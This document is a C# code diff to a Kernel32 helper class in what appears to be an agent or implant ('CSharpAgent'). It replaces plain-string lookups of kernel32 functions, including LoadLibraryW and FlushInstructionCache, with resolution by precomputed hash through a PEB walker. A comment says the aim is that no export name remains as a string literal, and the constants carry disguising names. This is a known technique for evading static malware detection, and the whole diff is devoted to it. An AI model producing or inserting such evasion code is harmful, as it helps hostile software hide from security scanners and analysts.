@@ -5,6 +5,12 @@ namespace CSharpAgent
 {
     internal class Kernel32
     {
+        // HashString() of each export; no export name is left as a string literal.
+        private const uint HashReadFirmwareTable = 0x976BBC1Bu;  // GetSystemFirmwareTable
+        private const uint HashLoadModule = 0xA73ADCBDu;  // LoadLibraryW
+        private const uint HashQueryNativeSystemInfo = 0x68DB9E09u;  // GetNativeSystemInfo
+        private const uint HashSyncCodeCache = 0x1B3891E9u;  // FlushInstructionCache
+
         public delegate uint GetSystemFirmwareTableDelegate(uint firmwareTableProviderSignature, uint firmwareTableID, byte[] firmwareTableBuffer, uint size);
         [UnmanagedFunctionPointer(CallingConvention.StdCall, CharSet = CharSet.Unicode)]
         public delegate IntPtr LoadLibraryWDelegate(string lpLibFileName);
@@ -47,13 +53,19 @@ namespace CSharpAgent
             IntPtr moduleHandle = PebWalker.ResolveModuleFromPeb("kernel32.dll");
             if (moduleHandle == IntPtr.Zero)
                 return false;
-            var getSystemFirmwareTable = PebWalker.ResolveDelegate<GetSystemFirmwareTableDelegate>("kernel32.dll", "GetSystemFirmwareTable");
-            var loadLibraryW = PebWalker.ResolveDelegate<LoadLibraryWDelegate>("kernel32.dll", "LoadLibraryW");
-            var getNativeSystemInfo = PebWalker.ResolveDelegate<GetNativeSystemInfoDelegate>("kernel32.dll", "GetNativeSystemInfo");
-            var flushInstructionCache = PebWalker.ResolveDelegate<FlushInstructionCacheDelegate>("kernel32.dll", "FlushInstructionCache");
-
-            if (getSystemFirmwareTable == null || loadLibraryW == null || getNativeSystemInfo == null || flushInstructionCache == null)
+            IntPtr ptrReadFirmwareTable = PebWalker.ResolveExportByHash(moduleHandle, HashReadFirmwareTable);
+            IntPtr ptrLoadModule = PebWalker.ResolveExportByHash(moduleHandle, HashLoadModule);
+            IntPtr ptrQueryNativeSystemInfo = PebWalker.ResolveExportByHash(moduleHandle, HashQueryNativeSystemInfo);
+            IntPtr ptrSyncCodeCache = PebWalker.ResolveExportByHash(moduleHandle, HashSyncCodeCache);
+            if (ptrReadFirmwareTable == IntPtr.Zero || ptrLoadModule == IntPtr.Zero ||
+                ptrQueryNativeSystemInfo == IntPtr.Zero || ptrSyncCodeCache == IntPtr.Zero)
                 return false;
+
+            var getSystemFirmwareTable = (GetSystemFirmwareTableDelegate)Marshal.GetDelegateForFunctionPointer(ptrReadFirmwareTable, typeof(GetSystemFirmwareTableDelegate));
+            var loadLibraryW = (LoadLibraryWDelegate)Marshal.GetDelegateForFunctionPointer(ptrLoadModule, typeof(LoadLibraryWDelegate));
+            var getNativeSystemInfo = (GetNativeSystemInfoDelegate)Marshal.GetDelegateForFunctionPointer(ptrQueryNativeSystemInfo, typeof(GetNativeSystemInfoDelegate));
+            var flushInstructionCache = (FlushInstructionCacheDelegate)Marshal.GetDelegateForFunctionPointer(ptrSyncCodeCache, typeof(FlushInstructionCacheDelegate));
+
             cachedKernel = new Kernel32(
                 moduleHandle,
                 getSystemFirmwareTable,
